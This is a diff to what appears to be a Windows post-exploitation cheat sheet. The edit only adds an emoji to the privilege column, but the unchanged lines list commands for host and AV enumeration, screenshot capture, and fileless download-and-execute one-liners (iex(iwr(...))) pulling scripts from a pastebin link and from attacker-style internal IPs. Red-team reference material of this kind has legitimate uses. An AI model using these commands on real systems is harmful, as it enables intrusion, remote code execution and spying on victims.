@@ -19,7 +19,7 @@
 
 |Description|Privileges|Interpreter|LolBin|
 |---|---|---|---|
-|target host enumeration|UserLand|cmd or powershell|systeminfo|
+|target host enumeration|🚶 UserLand|cmd or powershell|systeminfo|
 
     systeminfo|findstr "Host OS Type"
 
@@ -27,7 +27,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List Host Accounts|UserLand|powershell|
+|List Host Accounts|🚶 UserLand|powershell|
 
     Get-LocalUser|Select-Object Name,Enabled,Description
 
@@ -35,7 +35,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List last logon|UserLand|powershell|
+|List last logon|🚶 UserLand|powershell|
 
     Get-LocalUser|ft Name,Enabled,LastLogon
 
@@ -43,7 +43,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|Capture desktop screenshot and save to TMP (FileLess)|UserLand|powershell|
+|Capture desktop screenshot and save to TMP (FileLess)|🚶 UserLand|powershell|
 
     iex(iwr("https://pastebin.com/raw/L8BVTDV6"))
 
@@ -51,7 +51,7 @@
 
 |Description|Privileges|Interpreter|LolBin|
 |---|---|---|---|
-|Capture screenshots of mouseclicks for 4 seconds (storage: $Env:TMP)|UserLand|cmd or powershell|psr.exe|
+|Capture screenshots of mouseclicks for 4 seconds (storage: $Env:TMP)|🚶 UserLand|cmd or powershell|psr.exe|
 
     psr.exe /start /output $Env:TMP\SHot.zip /sc 1 /gui 0;Start-Sleep -Seconds 4;psr.exe /stop
 
@@ -59,7 +59,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List Host Schedule Tasks|UserLand|cmd or powershell|
+|List Host Schedule Tasks|🚶 UserLand|cmd or powershell|
 
     cmd /c schtasks|findstr "Ready Running"
 
@@ -67,7 +67,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List Host Process(s) Running|UserLand|powershell|
+|List Host Process(s) Running|🚶 UserLand|powershell|
 
     Get-Process|Select-Object Name,Path,Company,Product,StartTime
 
@@ -75,7 +75,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List Host Process(s) Running|UserLand|cmd or powershell|
+|List Host Process(s) Running|🚶 UserLand|cmd or powershell|
 
     cmd /c tasklist /SVC
 
@@ -83,7 +83,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|Stop remote process(s)|UserLand|cmd or powershell|
+|Stop remote process(s)|🚶 UserLand|cmd or powershell|
 
     cmd /c Taskkill /F /IM Python.exe
 
@@ -91,7 +91,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List Host Applications Installed.|UserLand|powershell|
+|List Host Applications Installed.|🚶 UserLand|powershell|
 
     Get-ItemProperty HKLM:\Software\Wow6432Node\Microsoft\Windows\CurrentVersion\Uninstall\* |Select-Object DisplayName, DisplayVersion|Format-Table -AutoSize
 
@@ -99,7 +99,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|Anti-Virus Enumeration|UserLand|powershell|
+|Anti-Virus Enumeration|🚶 UserLand|powershell|
 
     Get-MpComputerStatus
 
@@ -111,7 +111,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List established connections|UserLand|cmd or powershell|
+|List established connections|🚶 UserLand|cmd or powershell|
 
     cmd /c netstat -ano|findstr "ESTABLISHED"
 
@@ -119,7 +119,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List established connections|UserLand|powershell|
+|List established connections|🚶 UserLand|powershell|
 
     Get-NetTcpConnection -State "Established"|Format-Table -AutoSize
 
@@ -127,7 +127,7 @@
 
 |Description|Privileges|Interpreter|LolBin|
 |---|---|---|---|
-|Start firefox browser in sellected url|UserLand|cmd or powershell|firefox.exe|
+|Start firefox browser in sellected url|🚶 UserLand|cmd or powershell|firefox.exe|
 
     cmd /c start firefox.exe https://www.bing.com/search?q=hacking
 
@@ -135,7 +135,7 @@
 
 |Description|Privileges|Interpreter|LolBin|
 |---|---|---|---|
-|Start webserver in current directory|UserLand|cmd or powershell|python.exe|
+|Start webserver in current directory|🚶 UserLand|cmd or powershell|python.exe|
 
     python -m http.server --bind 192.168.1.72 8080
 
@@ -143,7 +143,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|Download cmdlet to target machine and exec (FileLess)|UserLand|powershell|
+|Download cmdlet to target machine and exec (FileLess)|🚶 UserLand|powershell|
  
     iex(iwr("http://192.168.1.72/webserver.ps1"))
 
@@ -151,7 +151,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|Download cmdlet to target machine and exec|UserLand|powershell|
+|Download cmdlet to target machine and exec|🚶 UserLand|powershell|
 
     iwr -Uri http://192.168.1.72/webserver.ps1 -OutFile $env:tmp\webserver.ps1
 
@@ -159,7 +159,7 @@
 
 |Description|Privileges|Interpreter|LolBin|
 |---|---|---|---|
-|Download cmdlet to target machine and exec (FileLess)|UserLand|powershell|Msxml2.XMLHTTP|
+|Download cmdlet to target machine and exec (FileLess)|🚶 UserLand|powershell|Msxml2.XMLHTTP|
 
     $h=New-Object -ComObject Msxml2.XMLHTTP;$h.open('GET','http://10.10.14.9:8000/ipw.ps1',$false);$h.send();iex $h.responseText
 
@@ -167,7 +167,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List target host Interfaces|UserLand|powershell|
+|List target host Interfaces|🚶 UserLand|powershell|
 
     Get-NetIPConfiguration|ft InterfaceAlias,InterfaceDescription,IPv4Address
 
@@ -175,7 +175,7 @@
 
 |Description|Privileges|Interpreter|LolBin|
 |---|---|---|---|
-|Fetch HTML headers|UserLand|powershell|curl.exe|
+|Fetch HTML headers|🚶 UserLand|powershell|curl.exe|
 
     cmd /c curl --head "https://example.com"
 
@@ -183,7 +183,7 @@
 
 |Description|Privileges|Interpreter|LolBin|
 |---|---|---|---|
-|List contents of remote directory|UserLand|cmd or powershell|curl.exe|
+|List contents of remote directory|🚶 UserLand|cmd or powershell|curl.exe|
 
     cmd /c curl --list-only "https://example.com/foo/"
 
@@ -191,7 +191,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List Host DNS Cache Entrys|UserLand|cmd or powershell|
+|List Host DNS Cache Entrys|🚶 UserLand|cmd or powershell|
 
     cmd /c ipconfig /displaydns|findstr /C:"Record Name" /C:"A (Host) Record"
 
@@ -199,7 +199,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List Host DNS Cache Entrys|UserLand|Wmi + powershell|
+|List Host DNS Cache Entrys|🚶 UserLand|Wmi + powershell|
 
     Get-WmiObject -query "Select * from MSFT_DNSClientCache" -Namespace "root\standardcimv2" -ErrorAction stop|Select-Object Entry,Name,Data|Format-Table -Wrap|Out-String
 
@@ -207,7 +207,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List Host DNS Cache Entrys|UserLand|powershell|
+|List Host DNS Cache Entrys|🚶 UserLand|powershell|
 
     Get-DNSClientCache|Select-Object Entry,Data|Format-Table -AutoSize
 
@@ -215,7 +215,7 @@
 
 |Description|Privileges|Interpreter|LolBin|
 |---|---|---|---|
-|List firewall rules|UserLand|cmd or powershell|netsh.exe|
+|List firewall rules|🚶 UserLand|cmd or powershell|netsh.exe|
 
     cmd /c netsh advfirewall show allprofiles
 
@@ -223,7 +223,7 @@
 
 |Description|Privileges|Interpreter|LolBin|
 |---|---|---|---|
-|List firewall rules|UserLand|cmd or powershell|netsh.exe|
+|List firewall rules|🚶 UserLand|cmd or powershell|netsh.exe|
 
     cmd /c netsh advfirewall show currentprofile
 
@@ -231,7 +231,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|List SMB shares|UserLand|powershell|
+|List SMB shares|🚶 UserLand|powershell|
 
     Get-SmbShare|Select-Object Name,Path,Description
 
@@ -239,7 +239,7 @@
 
 |Description|Privileges|Interpreter|
 |---|---|---|
-|Get browser User Agent|UserLand|powershell|
+|Get browser User Agent|🚶 UserLand|powershell|
 
     Get-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\internet settings" -Name 'User Agent' -ErrorAction SilentlyContinue|Select-Object 'User Agent'
 
